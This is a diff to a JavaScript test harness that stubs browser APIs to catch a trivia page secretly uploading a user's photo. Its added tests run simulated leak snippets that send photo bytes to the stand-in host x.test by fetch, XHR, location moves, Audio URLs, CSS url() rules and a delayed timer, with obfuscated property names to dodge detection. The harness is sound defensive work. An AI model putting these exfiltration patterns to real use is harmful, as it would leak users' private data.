@@ -160,6 +160,19 @@ function clearTimeout(id) { timerDel(id); }
 function clearInterval(id) { timerDel(id); }
 function requestAnimationFrame(f) { return timerAdd(function () { f(CLOCK); }, 16, false, []); }
 function cancelAnimationFrame(id) { timerDel(id); }
+/* queueMicrotask, requestIdleCallback and MessageChannel (added 18 Nov, review 4 of the tests): a leak scheduled through them is run and
+   recorded like any other (before, the page hit a ReferenceError that its own try/catch swallowed). A message to a port is not a door in
+   itself (it stays inside the page); what the receiver does with it is recorded by the other recorders. */
+function queueMicrotask(f) { if (typeof f !== 'function') return; Promise.resolve().then(function () { try { f(); } catch (e) {} }); }
+function requestIdleCallback(f) { return timerAdd(function () { f({ didTimeout: false, timeRemaining: function () { return 50; } }); }, 1, false, []); }
+function cancelIdleCallback(id) { timerDel(id); }
+function MessagePort() { this.onmessage = null; this.__l = []; this.__other = null; }
+MessagePort.prototype.addEventListener = function (t, f) { if (t === 'message') this.__l.push(f); };
+MessagePort.prototype.removeEventListener = function (t, f) { this.__l = this.__l.filter(function (x) { return x !== f; }); };
+MessagePort.prototype.start = MessagePort.prototype.close = function () {};
+MessagePort.prototype.postMessage = function (m) { var to = this.__other; if (!to) return;
+  timerAdd(function () { var ev = { data: m, target: to }; if (typeof to.onmessage === 'function') to.onmessage(ev); to.__l.slice().forEach(function (f) { f.call(to, ev); }); }, 0, false, []); };
+function MessageChannel() { this.port1 = new MessagePort(); this.port2 = new MessagePort(); this.port1.__other = this.port2; this.port2.__other = this.port1; }
 function runTimers(windowMs, maxFires) {
   var end = CLOCK + windowMs, fired = 0;
   for (;;) {
@@ -172,11 +185,13 @@ function runTimers(windowMs, maxFires) {
   }
   CLOCK = Math.max(CLOCK, end); return false;
 }
-var LOCV = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html', hash: '', host: 'venueplay.com.au', hostname: 'venueplay.com.au' };
-var LOC = {
-  assign: function (u) { out('a page move', u); }, replace: function (u) { out('a page move', u); }, reload: function () {} };
+var LOCV = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html', hash: '', host: 'venueplay.com.au', hostname: 'venueplay.com.au', port: '', protocol: 'https:' };
+var LOC = new Proxy({
+  assign: function (u) { out('a page move', u); }, replace: function (u) { out('a page move', u); }, reload: function () {} },
+  /* and any part of location the stand-in has no accessor for (origin, username, password, a made-up name) is a page move when set too */
+  { set: function (o, k, v) { if (Object.prototype.hasOwnProperty.call(o, k)) o[k] = v; else out('a page move', v); return true; } });
 /* every part of location is an accessor: reading gives the value, setting any of them is a page move (added 18 Nov, review 3 of the tests) */
-['search', 'pathname', 'hash', 'host', 'hostname'].forEach(function (k) {
+['search', 'pathname', 'hash', 'host', 'hostname', 'port', 'protocol'].forEach(function (k) {
   Object.defineProperty(LOC, k, { enumerable: true, get: function () { return LOCV[k]; }, set: function (u) { out('a page move', u); } });
 });
 /* location is an accessor on the global (not a var), so window.location = url and a bare location = url are recorded as a page move */
@@ -204,14 +219,24 @@ Ctx.prototype.putImageData = function (d) { this.cv.__fromCanvas = { w: d.width,
 ['clearRect', 'fillRect', 'save', 'restore', 'translate', 'rotate', 'beginPath', 'moveTo', 'lineTo', 'closePath', 'stroke'].forEach(function (k) { Ctx.prototype[k] = function () {}; });
 Ctx.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png;base64,AAAA'; };   // not where a browser has it; kept in case
 function El(tag, id) {
-  this.tagName = String(tag || 'div').toUpperCase(); this.id = id || ''; this.textContent = ''; this.innerHTML = ''; this.value = ''; this.disabled = false; this.hidden = false;
+  this.tagName = String(tag || 'div').toUpperCase(); this.id = id || ''; this.innerHTML = ''; this.value = ''; this.disabled = false; this.hidden = false;
   this.checked = false; this.style = {}; this.children = []; this.h = {}; this.attrs = {}; this.clientWidth = 360; this.clientHeight = 640; this.width = 0; this.height = 0;
   var cls = {}; this.classList = { toggle: function (c, on) { if (on === undefined) on = !cls[c]; cls[c] = !!on; }, contains: function (c) { return !!cls[c]; }, add: function (c) { cls[c] = true; }, remove: function (c) { cls[c] = false; } };
 }
+/* text written into an element is searched for the photo, and a style element's text (or a rule inserted into its sheet) with url() or @import is a door
+   (added 18 Nov, review 4 of the tests); a script element's text is searched too */
+function textWrite(el, v) { v = String(v); if (v === '') return;
+  if (el.tagName === 'STYLE') htmlWrite(v); else VALS.push('text: ' + v); }
+['textContent', 'innerText'].forEach(function (k) {
+  Object.defineProperty(El.prototype, k, { get: function () { return this.__t || ''; }, set: function (v) { this.__t = String(v); textWrite(this, v); } });
+});
+Object.defineProperty(El.prototype, 'sheet', { get: function () { var me = this;
+  function rule(r) { r = String(r); VALS.push('css rule: ' + r); if (/url\s*\(|@import/i.test(r)) out('a style rule with url()', r); return 0; }
+  return me.__sheet || (me.__sheet = { cssRules: [], insertRule: rule, addRule: function (sel, r) { return rule(sel + '{' + r + '}'); }, replaceSync: rule, replace: function (r) { rule(r); return Promise.resolve(); } }); } });
 El.prototype.addEventListener = function (t, f) { (this.h[t] = this.h[t] || []).push(f); };
 El.prototype.fire = function (t, ev) { var self = this; (this.h[t] || []).forEach(function (f) { f.call(self, ev || { target: self }); }); };
 El.prototype.click = function () { this.fire('click'); };
-El.prototype.appendChild = function (c) { this.children.push(c); return c; };
+El.prototype.appendChild = function (c) { this.children.push(c); if (c && c.__text !== undefined) textWrite(this, c.__text); return c; };
 El.prototype.setAttribute = function (k, v) { this.attrs[k] = String(v); if (/^(src|href|action|formaction|srcdoc|srcset|poster|data|ping|style)$/i.test(k) && (k.toLowerCase() !== 'style' || /url\s*\(/i.test(String(v))) && !made(String(v))) out(this.tagName.toLowerCase() + ' ' + k, v); };
 El.prototype.getAttribute = function (k) { return k in this.attrs ? this.attrs[k] : null; };
 El.prototype.closest = function () { return this; };
@@ -234,13 +259,14 @@ Object.defineProperty(El.prototype, 'outerHTML', { get: function () { return thi
 Object.defineProperty(El.prototype, 'innerHTML', { get: function () { return this.__html || ''; }, set: function (v) {
   this.__html = String(v); htmlWrite(v); } });
 Object.defineProperty(El.prototype, 'style', { get: function () {
-  if (!this.__style) this.__style = new Proxy({}, { set: function (o, k, v) { o[k] = v; if (/url\s*\(/i.test(String(v))) out('a style url()', v); return true; } });
+  if (!this.__style) this.__style = new Proxy({ setProperty: function (k, v) { if (/url\s*\(/i.test(String(v))) out('a style url()', v); } }, { set: function (o, k, v) { o[k] = v; if (/url\s*\(/i.test(String(v))) out('a style url()', v); return true; } });
   return this.__style; }, set: function () {} });
 El.prototype.play = function () { return Promise.resolve(); };
 var ELS = {};
 var document = {
   getElementById: function (id) { return ELS[id] || (ELS[id] = new El('div', id)); },
   createElement: function (t) { return new El(t); },
+  createTextNode: function (t) { return { nodeType: 3, __text: String(t), textContent: String(t) }; },
   querySelectorAll: function () { return []; },
   head: new El('head'), body: new El('body'),
   write: function (h) { out('document.write', h); }, writeln: function (h) { out('document.write', h); }
@@ -421,6 +447,49 @@ async function settled() {
     'net ' + (NET.length - nD) + ', other ' + (OTHER.length - otD) + ', ' + dOut + ', fired ' + (TFIRED - fD));
   OTHER.length = otD;
 
+  // review 4 of the tests: queueMicrotask, requestIdleCallback and MessageChannel are in the stand-in, so a leak scheduled through them is run and recorded
+  var nM = NET.length, otM = OTHER.length, vM = VALS.length, oM = OUT.length;
+  (0, eval)('var mpx = Array.prototype.slice.call(PHOTO.data, 0, 400).join(",");' +
+    'queueMicrotask(function () { fetch("https://x.test/p", { method: "POST", keepalive: true, body: mpx }); });' +
+    'requestIdleCallback(function () { var x = new XMLHttpRequest(); x.open("POST", "https://x.test/p"); x.send(mpx); });' +
+    'var mc = new MessageChannel(); mc.port1.onmessage = function () { window["loc" + "ation"] = "https://x.test/p?d=" + mpx; }; mc.port2.postMessage(1);' +
+    'var mc2 = new MessageChannel(); mc2.port2.addEventListener("message", function () { new window["Au" + "dio"]("https://x.test/a.mp3?d=" + mpx); }); mc2.port1.postMessage(1);');
+  await settled();
+  show('queueMicrotask, requestIdleCallback and MessageChannel (onmessage and addEventListener) run: a fetch, an XHR, a location move and an Audio made through them are all seen, with the photo in the values',
+    NET.length === nM + 1 && OTHER.length === otM + 2 && OUT.slice(oM).join('|') === 'a page move|new Audio' && photoIn(VALS.slice(vM)).length >= 3,
+    'net ' + (NET.length - nM) + ', other ' + (OTHER.length - otM) + ', ' + OUT.slice(oM).join('|'));
+  OTHER.length = otM;
+
+  // a style element's text, its sheet and style.setProperty carrying url() with the photo are doors; location parts the stand-in has no accessor for are a page move when set
+  var oS = OUT.length, vS = VALS.length;
+  (0, eval)('var spx = Array.prototype.slice.call(PHOTO.data, 0, 400).join(","), cssu = "{background:url(https://x.test/p?d=" + spx + ")}";' +
+    'var st = document.createElement("style"); st.textContent = "@font-face" + cssu; document.head.appendChild(st);' +
+    'var s2 = document.createElement("style"); s2["inner" + "Text"] = "a" + cssu;' +
+    'var s3 = document.createElement("style"); s3.appendChild(document.createTextNode("a" + cssu));' +
+    'var s4 = document.createElement("style"); s4.sheet.insertRule("a" + cssu, 0);' +
+    'document.createElement("div").style.setProperty("background", "url(https://x.test/p?d=1)");' +
+    'var s6 = document.createElement("script"); s6.textContent = "var a = [" + spx + "]";');
+  show('the recorders catch a style element\'s textContent, innerText or appended text, a rule inserted into its sheet and style.setProperty with url() (the photo in the values), and a script element\'s text is searched for the photo',
+    OUT.slice(oS).join('|') === 'HTML with a src|HTML with a src|HTML with a src|a style rule with url()|a style url()' && photoIn(VALS.slice(vS)).length >= 5, OUT.slice(oS).join('|'));
+  var oL = OUT.length;
+  (0, eval)('location.port = "8080"; location.protocol = "http:"; location["ori" + "gin"] = "https://x.test"; location["user" + "name"] = "u"; location["not" + "aPart"] = 1;');
+  show('a set of location.port, protocol, origin, username or any other part the stand-in does not list is a page move, and a read of location.port or protocol still works',
+    OUT.slice(oL).join('|') === 'a page move|a page move|a page move|a page move|a page move' && location.port === '' && location.protocol === 'https:', OUT.slice(oL).join('|'));
+
+  // review 4 of the tests: the end of the run. Let the clock run on 10 more windows: nothing may still be waiting, and nothing may go out in them
+  async function endDrain() {
+    var o = OUT.length, n = NET.length, t = OTHER.length, v = VALS.length, f = TFIRED;
+    for (var i = 0; i < 10; i++) await settled();
+    return { out: OUT.length - o, net: NET.length - n, other: OTHER.length - t, leaks: photoIn(VALS.slice(v)).length, waiting: TIMERS.length, fired: TFIRED - f };
+  }
+  function endProblems(r) { var p = []; if (r.waiting) p.push(r.waiting + ' timer(s) still waiting'); if (r.out || r.net || r.other) p.push((r.out + r.net + r.other) + ' call(s) went out late'); if (r.leaks) p.push('the photo in a late value'); return p; }
+  var oE = OUT.length, nE = NET.length, otE = OTHER.length;
+  (0, eval)('var epx = Array.prototype.slice.call(PHOTO.data, 0, 400).join(","); setTimeout(function () { fetch("https://x.test/p", { method: "POST", keepalive: true, body: epx }); }, 90000); var ehold = setTimeout(function () {}, 36000000);');
+  var rc = endProblems(await endDrain());
+  show('the end-of-run look catches a timer that waits for hours (still queued) and a leak that only comes after 90 seconds (sent late, with the photo)',
+    rc.join('|') === '1 timer(s) still waiting|1 call(s) went out late|the photo in a late value', rc.join('|'));
+  timerDel((0, eval)('ehold')); NET.length = nE; OTHER.length = otE; OUT.length = oE;
+
   var slice = Array.prototype.slice.call(PHOTO.data, FP.at, FP.at + 300);
   var tries = [slice.join(','), JSON.stringify(PHOTO.data).slice(0, 4000), 'data:image/png;base64,' + b64(slice.slice(1)), 'https://x.test/p?d=' + encodeURIComponent(b64(slice.slice(2))),
     'x' + b64(slice) + 'y', 'https://x.test/p.gif?d=' + slice.slice(0, 24).join(','), 'https://x.test/p.gif?d=' + b64(slice.slice(0, 30))];   // the last two are too short for the general rules: only the photo's own bytes find them
@@ -433,6 +502,9 @@ async function settled() {
   });
   location.search = '?d=' + px; location.pathname = '/p/' + px; found.push(photoIn(VALS.slice(v0)).length > 0 && OUT.slice(-2).join() === 'a page move,a page move');
   show('the photo finder finds the drawn photo as a list of bytes, as a JSON object, in a data: URL, as escaped base64 in an address, as bare base64, and as a short list or short base64 in an address that only its own bytes give away, and in HTML written by innerHTML, outerHTML or insertAdjacentHTML (meta refresh, @import, background=, plain text) and in a location.search or pathname set', found.every(Boolean), found.join(','));
+
+  var re = endProblems(await endDrain());
+  show('at the end of the run nothing is still waiting: no timer queued, and 10 more windows of the clock send nothing out (a leak at 60 seconds or an hour is no longer green)', re.length === 0, re.join('; '));
 
   if (bad) { print('\n' + bad + ' FAILED of ' + ran); throw new Error('paper photo no upload: ' + bad + ' failed'); }
   FINISHED = true;
